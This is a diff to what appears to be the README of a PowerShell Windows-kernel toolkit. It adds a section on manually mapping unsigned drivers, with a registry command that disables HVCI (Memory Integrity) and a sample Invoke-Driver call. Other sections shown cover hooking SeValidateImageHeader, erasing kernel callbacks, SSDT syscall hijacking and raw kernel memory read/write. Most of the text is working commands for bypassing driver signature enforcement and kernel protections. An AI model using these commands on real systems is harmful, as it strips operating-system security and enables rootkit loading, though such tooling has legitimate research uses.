@@ -239,7 +239,7 @@ Get-CreateThreadCallbacks # -Slot 0 -Erase
 Get-CreateProcessCallback # -Slot 6 -Erase
 ```
 
-### 7. g_CiOptions Information
+### 7. Driver Bypass -> g_CiOptions Information
 
 Retrieve the `g_CiOptions` address dynamically and decode the active `CodeIntegrityOptions` flags.
 
@@ -255,7 +255,7 @@ if ($g_CiOptions -ne $null) {
   Get-EnumFlags -EnumType 'CodeIntegrityOptions' -Value $CiOptions | Format-Table
 }
 ````
-### 8. SeValidateImageHeaderHook
+### 8. Driver Bypass -> SeValidateImageHeaderHook
 
 Retrieve the `SeValidateImageHeader` address dynamically and Hook it, to allow load Un Sigen Driver's.
 
@@ -275,7 +275,31 @@ Write-Host
 Invoke-SeValidateImageHeaderHook -Remove
 Write-Host
 ````
-### 9. Spoof NT Build Number
+### 9. Driver Bypass -> Using Manual Mapping
+
+Load Unsign driver using kernel internal call's and solve exports
+
+> [!WARNING]
+> On Windows builds 22000 and higher, particularly when VBS (Virtualization-Based Security) or HVCI (Memory Integrity) is enabled,
+> any attempt to hook or modify protected kernel memory structures will likely trigger a system crash (BSOD).
+> This risk is significantly heightened during the driver load process, as the kernel actively monitors and validates integrity before executing the hooked function.
+>
+
+```powershell
+How to disable hvci under windows 11 > Apply & Reboot
+https://learn.microsoft.com/en-us/windows/security/hardware-security/enable-virtualization-based-protection-of-code-integrity?tabs=security
+& reg add "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard\Scenarios\HypervisorEnforcedCodeIntegrity" /v "Enabled" /t REG_DWORD /d 0 /f
+
+Invoke-Driver -DriverPath 'D:\Working Project\Scripts\AdvCare.sys' -DeviceName 'AdvCare' -DriverName 'Device'
+----------------------------------
+DriverObject : -140169415395488
+ImageBase    : -140169463234560
+ImageSize    : 32768
+EntryPoint   : -140169463230160
+NtStatus     : 0
+Handle       : 6028
+````
+### 10. Spoof NT Build Number
 
 Modify the reported NT build number across three system layers: Registry, KUSER_SHARED_DATA, and Kernel.
 
@@ -290,7 +314,7 @@ Spoof-NtBuildNumber -NewBuildNumber 26000 -SpoofLevel Kernel
 Spoof-NtBuildNumber -NewBuildNumber 26000 -SpoofLevel KUser
 Spoof-NtBuildNumber -NewBuildNumber 26000 -SpoofLevel Registry
 ````
-### 10. Get-KernelThreadList
+### 11. Get-KernelThreadList
 
 Forensically extracts active kernel-mode thread objects (ETHREAD) from the system memory. 
 
@@ -307,7 +331,7 @@ Index ProcessName    PETHREAD_Address   ThreadID IsMainThread PreviousMode Previ
     1 powershell_ise 0xFFFFC3823EEAA080   5656         True 1 (UserMode) 0xFFFFC3823EEAA2B2 0xFFFFC3823EEAA568 134261727195048761 17/06/2026 15:25:19.504
     2 powershell_ise 0xFFFFC3823FFE6080   4780        False 1 (UserMode) 0xFFFFC3823FFE62B2 0xFFFFC3823FFE6568 134261727195120853 17/06/2026 15:25:19.512
 ````
-### 11. Ssdt Callback Hijack For Win32K, Ntoskrnl.exe For \ Main, Shaddow \
+### 12. Ssdt Callback Hijack For Win32K, Ntoskrnl.exe For \ Main, Shaddow \
 So, Nt Syscall Main table based hijack, work For both windows 10-11,
 Second one's, not, only for windows 10, MS harden the security.
 ````powershell
@@ -388,7 +412,7 @@ Write-Host "$(Get-StatusString $Result3)" -ForegroundColor $Color3
 Write-Host "---------------------------------" -ForegroundColor Gray
 Write-Host "[+] All execution routines finished." -ForegroundColor Green
 ````
-### 12. Hardware-vs-Software-MemoryBridge
+### 13. Hardware-vs-Software-MemoryBridge
 A side-by-side comparison of manual page table walking versus standard API memory acquisition
 ```powershell
 Clear-Host
@@ -450,7 +474,7 @@ if ($PhysicalAddress -notin @(0,1)) {
     Get-UnsignedPhysical -Address $HandleAddress -Size 96 -OutBytes | Format-HexView -Mode 16x
 }
 ```
-### 13. Remap arbitrary kernel memory into user space via page table manipulation.
+### 14. Remap arbitrary kernel memory into user space via page table manipulation.
 A side-by-side comparison of manual page table walking versus standard API memory acquisition
 ```powershell
 Clear-Host
@@ -465,7 +489,7 @@ if ($BindObj -ne $null) {
 }
 Read-VirtualAddress -VA $TargetVA -AsShort
 ```
-### 14. Object Explorer, List of Device, Driver Path, SymLink.
+### 15. Object Explorer, List of Device, Driver Path, SymLink.
 Parsing kernel object directories to extract device names, associated driver paths, and symbolic links
 ```powershell
 Clear-Host
@@ -498,7 +522,7 @@ if ($Devices) {
     }
 }
 ```
-### 15. Kernel Memory Operations
+### 16. Kernel Memory Operations
 
 Perform read and write operations on physical memory addresses using various driver-specific implementations. 
 
